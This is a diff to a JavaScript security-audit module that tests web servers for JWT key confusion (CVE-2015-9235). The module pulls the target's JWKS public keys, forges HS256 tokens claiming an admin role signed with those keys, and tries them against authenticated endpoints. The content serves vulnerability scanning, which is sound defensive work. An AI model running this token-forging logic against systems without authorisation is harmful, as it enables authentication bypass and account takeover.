@@ -1,4 +1,5 @@
 'use strict';
+const { withGivenPath } = require('./givenPath');
 /**
  * jwtKeyConfusionAuditor.js — JWT Key Confusion & Algorithm Downgrade Engine (CVE-2015-9235 / CWE-347)
  *
@@ -70,11 +71,24 @@ async function auditJwtKeyConfusion(targetUrl, options = {}) {
   // 1. Check for JWKS public key endpoint
   const jwksUrls = ['/.well-known/jwks.json', '/api/auth/jwks', '/oauth/jwks'];
   let publicKeysFound = false;
-
+  /*
+   * THE TARGET'S OWN KEY (2026-12-27, found while building the labelled corpus). The forged token used to be signed
+   * with a PLACEHOLDER public key, so the attack it is named after (HS256 signed with the server's RSA public key)
+   * was never actually tried; a hit only meant "any HS256 token is accepted". Now every RSA key in the JWKS is turned
+   * into its PEM, in the spellings servers commonly compare (with and without the final newline), and tried.
+   */
+  const pems = [];
   for (const jPath of jwksUrls) {
     const res = await httpRequest(`${origin}${jPath}`);
     if (res.status === 200 && res.body && res.body.includes('"keys"')) {
       publicKeysFound = true;
+      try {
+        for (const jwk of (JSON.parse(res.body).keys || []).filter((k) => k && k.kty === 'RSA').slice(0, 3)) {
+          const pem = crypto.createPublicKey({ key: { kty: 'RSA', n: jwk.n, e: jwk.e }, format: 'jwk' }).export({ type: 'spki', format: 'pem' }).toString();
+          pems.push(pem, pem.trimEnd());
+          try { const rsa = crypto.createPublicKey({ key: { kty: 'RSA', n: jwk.n, e: jwk.e }, format: 'jwk' }).export({ type: 'pkcs1', format: 'pem' }).toString(); pems.push(rsa, rsa.trimEnd()); } catch (_) { /* spki only */ }
+        }
+      } catch (_) { /* unreadable JWKS: only the unverified-signature probe below */ }
       break;
     }
   }
@@ -83,13 +97,15 @@ async function auditJwtKeyConfusion(targetUrl, options = {}) {
   const testHeader = base64Url(JSON.stringify({ alg: 'HS256', typ: 'JWT' }));
   const testPayload = base64Url(JSON.stringify({ sub: 'audit-probe', role: 'admin', exp: Math.floor(Date.now() / 1000) + 3600 }));
   const dummyPublicKey = '-----BEGIN PUBLIC KEY-----\nMIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEA0...\n-----END PUBLIC KEY-----';
-  const signature = base64Url(crypto.createHmac('sha256', dummyPublicKey).update(`${testHeader}.${testPayload}`).digest());
-  const forgedToken = `${testHeader}.${testPayload}.${signature}`;
+  const sign = (secret) => `${testHeader}.${testPayload}.${base64Url(crypto.createHmac('sha256', secret).update(`${testHeader}.${testPayload}`).digest())}`;
+  // the real attack first (one token per PEM spelling), then a token no correct server can accept
+  const forgedTokens = [...pems.map((pem) => ({ token: sign(pem), kind: 'key-confusion' })), { token: sign(dummyPublicKey), kind: 'unverified' }];
+  let forgedToken = forgedTokens[0].token;
 
   // 3. Test authenticated endpoint with the forged key-confusion token
-  const authEndpoints = (options.endpoints && options.endpoints.length > 0)
+  const authEndpoints = withGivenPath(u, (options.endpoints && options.endpoints.length > 0)
     ? options.endpoints
-    : ['/api/me', '/api/user', '/api/profile'];
+    : ['/api/me', '/api/user', '/api/profile']);
 
   for (const ep of authEndpoints.slice(0, 3)) {
     const testUrl = `${origin}${ep.startsWith('/') ? ep : '/' + ep}`;
@@ -101,18 +117,18 @@ async function auditJwtKeyConfusion(targetUrl, options = {}) {
       continue;
     }
 
-    const resAuth = await httpRequest(testUrl, {
-      method: 'GET',
-      headers: {
-        'Authorization': `Bearer ${forgedToken}`
-      }
-    });
+    let resAuth = { status: 0 }; let hitKind = '';
+    for (const t of forgedTokens) {
+      resAuth = await httpRequest(testUrl, { method: 'GET', headers: { 'Authorization': `Bearer ${t.token}` } });
+      if (resAuth.status === 200) { hitKind = t.kind; forgedToken = t.token; break; }
+    }
 
-    // Only if baseline was 401/403 AND the forged HS256 token bypassed it to return 200
+    // Only if baseline was 401/403 AND a forged HS256 token bypassed it to return 200
     if (resAuth.status === 200) {
       findings.push({
         severity: 'CRITICAL',
-        title: `JWT Key Confusion / Algorithm Downgrade Vulnerability on '${ep}'`,
+        key: hitKind === 'key-confusion' ? 'jwt_key_confusion' : 'jwt_signature_not_verified',
+        title: hitKind === 'key-confusion' ? `JWT Key Confusion: an HS256 token signed with the server's own RSA public key is accepted on '${ep}'` : `JWT signature not verified: a forged HS256 token is accepted on '${ep}'`,
         cwe: 'CWE-347: Improper Verification of Cryptographic Signature (CVE-2015-9235)',
         cvss: 9.8,
         targetUrl: testUrl,
